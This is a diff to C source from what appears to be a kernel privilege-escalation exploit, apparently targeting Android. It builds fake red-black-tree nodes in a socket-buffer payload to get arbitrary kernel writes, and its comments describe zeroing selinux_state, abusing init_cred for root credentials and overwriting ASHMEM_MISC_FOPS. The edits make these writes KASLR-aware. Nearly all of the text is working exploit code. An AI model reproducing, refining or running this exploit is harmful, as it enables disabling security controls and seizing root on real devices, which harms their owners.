@@ -734,14 +734,16 @@ int prepare_skb_payload(uintptr_t base, int payload_mode) {
         } else if (pselect_custom_write == 3) {
           fake_right = pselect_custom_value;
         } else if (pselect_custom_write == 2) {
-          /* Write 2 (cred): child = REAL init_cred (P0 address).
+          /* Write 2 (cred): child = REAL init_cred via image VA (KASLR-aware).
            * child->__rb_parent_color corrupts init_cred.usage (bytes 0-7)
            * but that's just a ref count — large value = won't be freed.
            * uid/caps/security/user_ns all stay intact at offsets 8+. */
-          fake_right = data_addr(g_init_cred_image);
+          fake_right = text_addr(g_init_cred_image);
         } else {
-          /* Write 1 (selinux): child = base+0x100 → byte0=0, byte1=1 */
-          fake_right = base + 0x100;
+          /* Write 1 (selinux): fake_right = 0 and fake_parent is 8-byte
+           * aligned (RB_RED), so rb_erase_cached writes 8 zero bytes at
+           * pselect_custom_target and returns without rebalancing. */
+          fake_right = 0;
         }
       } else {
         fake_right = 0;  /* leaf: write 0 */
@@ -750,7 +752,17 @@ int prepare_skb_payload(uintptr_t base, int payload_mode) {
       if (pselect_custom_write == 2) {
         fake_fops = payload_base + CRED_COPY_OFF;
       }
-      fake_parent = pselect_custom_target - 8;
+      uintptr_t target = pselect_custom_target;
+      if (pselect_custom_write == 1 || pselect_custom_write == 4) {
+        target = text_addr(target);
+      }
+      if (pselect_custom_write == 1) {
+        target &= ~(uintptr_t)7;  /* selinux_state base */
+      }
+      pr_info("PI write mode=%d image=%016zx resolved=%016zx right=%016zx\n",
+              pselect_custom_write, pselect_custom_target, target,
+              (size_t)fake_right);
+      fake_parent = target - 8;
       if (!pselect_custom_value) {
         pselect_custom_value = fake_fops;
       }
@@ -779,7 +791,7 @@ int prepare_skb_payload(uintptr_t base, int payload_mode) {
      * pi_right = ASHMEM_MISC_FOPS (child that gets rb_set_parent called on it)
      * rb_set_parent(child=MISC_FOPS, parent=fake_fops) writes fake_fops|color to *MISC_FOPS */
     write_pc = fake_fops;
-    write_right = data_addr(ASHMEM_MISC_FOPS);
+    write_right = text_addr(ASHMEM_MISC_FOPS);
     write_left = 0;
   }
   if (payload_mode == PAGE_PAYLOAD_SLIDE) {
